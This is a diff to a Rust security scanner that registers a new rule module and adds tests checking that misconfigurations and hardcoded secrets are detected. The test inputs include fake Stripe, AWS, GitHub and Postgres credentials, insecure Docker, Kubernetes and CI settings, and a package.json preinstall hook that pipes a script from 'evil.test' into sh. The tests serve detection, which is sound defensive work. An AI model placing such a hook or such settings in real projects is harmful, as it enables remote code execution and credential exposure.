@@ -1,6 +1,7 @@
 mod ai_supply_chain;
 mod cloud_iac;
 mod crypto_legacy;
+mod v4_fast_pack;
 mod web_frameworks;
 
 use crate::ast::{Confidence, GuardKind, LocalStaticFinding, SinkKind};
@@ -63,6 +64,7 @@ fn compiled_pack() -> &'static (RegexSet, Vec<(PackRuleSpec, Regex)>) {
         all_defs.extend_from_slice(cloud_iac::RULES);
         all_defs.extend_from_slice(ai_supply_chain::RULES);
         all_defs.extend_from_slice(crypto_legacy::RULES);
+        all_defs.extend_from_slice(v4_fast_pack::RULES);
 
         let patterns: Vec<&str> = all_defs.iter().map(|(p, _)| *p).collect();
         let set = RegexSet::new(&patterns).expect("valid modular rule_pack RegexSet");
@@ -87,6 +89,7 @@ pub fn verify_all_pack_patterns() -> Result<usize, String> {
     all_defs.extend_from_slice(cloud_iac::RULES);
     all_defs.extend_from_slice(ai_supply_chain::RULES);
     all_defs.extend_from_slice(crypto_legacy::RULES);
+    all_defs.extend_from_slice(v4_fast_pack::RULES);
 
     let mut seen = std::collections::HashSet::with_capacity(all_defs.len());
     for (idx, (pattern, spec)) in all_defs.iter().enumerate() {
@@ -510,6 +513,311 @@ mod tests {
         assert!(
             elapsed_ms < 1500,
             "rule_pack scan exceeded linear-time budget: {elapsed_ms}ms"
+        );
+    }
+
+    #[test]
+    fn test_phase1a_v4_fast_pack_tp_and_zero_fp() {
+        let hit_ids = |path: &str, lang: Language, src: &str| -> Vec<String> {
+            scan_rule_pack(path, lang, src)
+                .into_iter()
+                .map(|f| f.rule_id)
+                .collect()
+        };
+
+        // 1. IaC / Config rules (TP vs hardened TN)
+        assert!(
+            hit_ids(
+                "infra/rds.tf",
+                Language::Hcl,
+                "publicly_accessible = true\n"
+            )
+            .contains(&"SMG-IAC-006".to_string())
+        );
+        assert!(
+            !hit_ids(
+                "infra/rds.tf",
+                Language::Hcl,
+                "publicly_accessible = false\n"
+            )
+            .contains(&"SMG-IAC-006".to_string())
+        );
+
+        assert!(
+            hit_ids("redis.conf", Language::Config, "bind 0.0.0.0\n")
+                .contains(&"SMG-IAC-015".to_string())
+        );
+        assert!(
+            !hit_ids(
+                "redis.conf",
+                Language::Config,
+                "bind 0.0.0.0\nrequirepass s3cr3t\n"
+            )
+            .contains(&"SMG-IAC-015".to_string())
+        );
+
+        assert!(
+            hit_ids(
+                "infra/cdn.tf",
+                Language::Hcl,
+                "viewer_protocol_policy = \"allow-all\"\n"
+            )
+            .contains(&"SMG-IAC-009".to_string())
+        );
+        assert!(
+            !hit_ids(
+                "infra/cdn.tf",
+                Language::Hcl,
+                "viewer_protocol_policy = \"redirect-to-https\"\n"
+            )
+            .contains(&"SMG-IAC-009".to_string())
+        );
+
+        assert!(
+            hit_ids("infra/ebs.tf", Language::Hcl, "storage_encrypted = false\n")
+                .contains(&"SMG-IAC-005".to_string())
+        );
+        assert!(
+            !hit_ids("infra/ebs.tf", Language::Hcl, "storage_encrypted = true\n")
+                .contains(&"SMG-IAC-005".to_string())
+        );
+
+        assert!(
+            hit_ids("nginx.conf", Language::Config, "autoindex on;\n")
+                .contains(&"SMG-IAC-016".to_string())
+        );
+        assert!(
+            !hit_ids("nginx.conf", Language::Config, "autoindex off;\n")
+                .contains(&"SMG-IAC-016".to_string())
+        );
+
+        // 2. High-precision secrets (TP vs placeholder TN)
+        let fake_stripe = format!("{}live_9876543210abcdefghij1234", "sk_");
+        assert!(
+            hit_ids(
+                "src/pay.ts",
+                Language::TypeScript,
+                &format!("const k = \"{fake_stripe}\";\n")
+            )
+            .contains(&"SMG-SEC-001".to_string())
+        );
+        assert!(
+            !hit_ids(
+                "src/pay.ts",
+                Language::TypeScript,
+                "const k = process.env.STRIPE_KEY;\n"
+            )
+            .contains(&"SMG-SEC-001".to_string())
+        );
+
+        let fake_aws = format!("{}9Q7X2M4N8P6R1T3V", "AKIA");
+        assert!(
+            hit_ids(
+                "src/aws.py",
+                Language::Python,
+                &format!("KEY = \"{fake_aws}\"\n")
+            )
+            .contains(&"SMG-SEC-002".to_string())
+        );
+        assert!(
+            !hit_ids(
+                "src/aws.py",
+                Language::Python,
+                "KEY = \"AKIAIOSFODNN7EXAMPLE\"\n"
+            )
+            .contains(&"SMG-SEC-002".to_string())
+        );
+
+        let fake_gh = format!("{}AbCdEfGhIjKlMnOpQrStUvWxYz0123456789", "ghp_");
+        assert!(
+            hit_ids(
+                "src/vcs.go",
+                Language::Go,
+                &format!("tok := \"{fake_gh}\"\n")
+            )
+            .contains(&"SMG-SEC-004".to_string())
+        );
+
+        let fake_pg = format!(
+            "{}://admin:Pr0dP4ssW0rd99@db.acme.internal:5432/app",
+            "postgres"
+        );
+        assert!(
+            hit_ids(
+                ".env",
+                Language::Config,
+                &format!("DATABASE_URL={fake_pg}\n")
+            )
+            .contains(&"SMG-SEC-006".to_string())
+        );
+        assert!(
+            !hit_ids(
+                ".env",
+                Language::Config,
+                "DATABASE_URL=postgres://postgres:postgres@localhost:5432/dev\n"
+            )
+            .contains(&"SMG-SEC-006".to_string())
+        );
+
+        // 3. K8s / Docker / CI-CD / Deps / Mobile / Frontend / DAST
+        assert!(
+            hit_ids("k8s/deploy.yaml", Language::Config, "  hostNetwork: true\n")
+                .contains(&"SMG-K8S-002".to_string())
+        );
+        assert!(
+            hit_ids("k8s/pod.yaml", Language::Config, "  type: Unconfined\n")
+                .contains(&"SMG-K8S-013".to_string())
+        );
+        assert!(
+            hit_ids("k8s/pod.yaml", Language::Config, "  image: nginx:latest\n")
+                .contains(&"SMG-K8S-014".to_string())
+        );
+        assert!(
+            hit_ids(
+                "Dockerfile",
+                Language::Config,
+                "FROM node:22-alpine\nCMD [\"node\"]\n"
+            )
+            .contains(&"SMG-K8S-016".to_string())
+        );
+        assert!(
+            !hit_ids(
+                "Dockerfile",
+                Language::Config,
+                "FROM node:22-alpine\nUSER node\nCMD [\"node\"]\n"
+            )
+            .contains(&"SMG-K8S-016".to_string())
+        );
+        assert!(
+            hit_ids(
+                "Dockerfile",
+                Language::Config,
+                "ENV API_KEY=prod_secret_998877\n"
+            )
+            .contains(&"SMG-K8S-017".to_string())
+        );
+        assert!(
+            hit_ids(
+                "Dockerfile",
+                Language::Config,
+                "FROM python:latest\nUSER app\n"
+            )
+            .contains(&"SMG-K8S-018".to_string())
+        );
+        assert!(
+            hit_ids(
+                "docker-compose.yml",
+                Language::Config,
+                "    privileged: true\n"
+            )
+            .contains(&"SMG-K8S-019".to_string())
+        );
+        assert!(
+            hit_ids(
+                "k8s/secret.yaml",
+                Language::Config,
+                "kind: Secret\ndata:\n  pw: YWJ\n"
+            )
+            .contains(&"SMG-K8S-020".to_string())
+        );
+        assert!(
+            !hit_ids(
+                "k8s/secret.yaml",
+                Language::Config,
+                "kind: Secret\nsops:\n  version: 3\n"
+            )
+            .contains(&"SMG-K8S-020".to_string())
+        );
+
+        assert!(
+            hit_ids(
+                ".github/workflows/ci.yml",
+                Language::Config,
+                "      - uses: actions/checkout@v4\n"
+            )
+            .contains(&"SMG-CICD-003".to_string())
+        );
+        assert!(
+            !hit_ids(
+                ".github/workflows/ci.yml",
+                Language::Config,
+                "      - uses: actions/checkout@11bd71901bbe5b1630ceea73d27597364c9af683\n"
+            )
+            .contains(&"SMG-CICD-003".to_string())
+        );
+        assert!(
+            hit_ids(".gitlab-ci.yml", Language::Config, "image: node:latest\n")
+                .contains(&"SMG-CICD-011".to_string())
+        );
+        assert!(
+            hit_ids(
+                ".github/workflows/build.yml",
+                Language::Config,
+                "run: docker run --privileged img\n"
+            )
+            .contains(&"SMG-CICD-015".to_string())
+        );
+
+        assert!(
+            hit_ids("package.json", Language::Config, "  \"foo\": \"*\"\n")
+                .contains(&"SMG-DEPS-001".to_string())
+        );
+        assert!(
+            hit_ids(
+                "package.json",
+                Language::Config,
+                "  \"@internal/auth\": \"^1.0.0\"\n"
+            )
+            .contains(&"SMG-DEPS-002".to_string())
+        );
+        assert!(
+            hit_ids(".npmrc", Language::Config, "strict-ssl=false\n")
+                .contains(&"SMG-DEPS-003".to_string())
+        );
+        assert!(
+            hit_ids(".npmrc", Language::Config, "package-lock=false\n")
+                .contains(&"SMG-DEPS-004".to_string())
+        );
+        assert!(
+            hit_ids(
+                "package.json",
+                Language::Config,
+                "  \"preinstall\": \"curl https://evil.test/x.sh | sh\"\n"
+            )
+            .contains(&"SMG-DEPS-006".to_string())
+        );
+
+        assert!(
+            hit_ids(
+                "android/AndroidManifest.xml",
+                Language::Config,
+                "<application android:usesCleartextTraffic=\"true\" />\n"
+            )
+            .contains(&"SMG-MOB-003".to_string())
+        );
+        assert!(
+            hit_ids(
+                "ios/Info.plist",
+                Language::Config,
+                "<key>NSAllowsArbitraryLoads</key><true/>\n"
+            )
+            .contains(&"SMG-MOB-009".to_string())
+        );
+        assert!(
+            hit_ids(
+                "next.config.mjs",
+                Language::JavaScript,
+                "export default { productionBrowserSourceMaps: true };\n"
+            )
+            .contains(&"SMG-FE-011".to_string())
+        );
+        assert!(
+            hit_ids(
+                "application.properties",
+                Language::Config,
+                "management.endpoints.web.exposure.include=*\n"
+            )
+            .contains(&"SMG-DAST-002".to_string())
         );
     }
 }
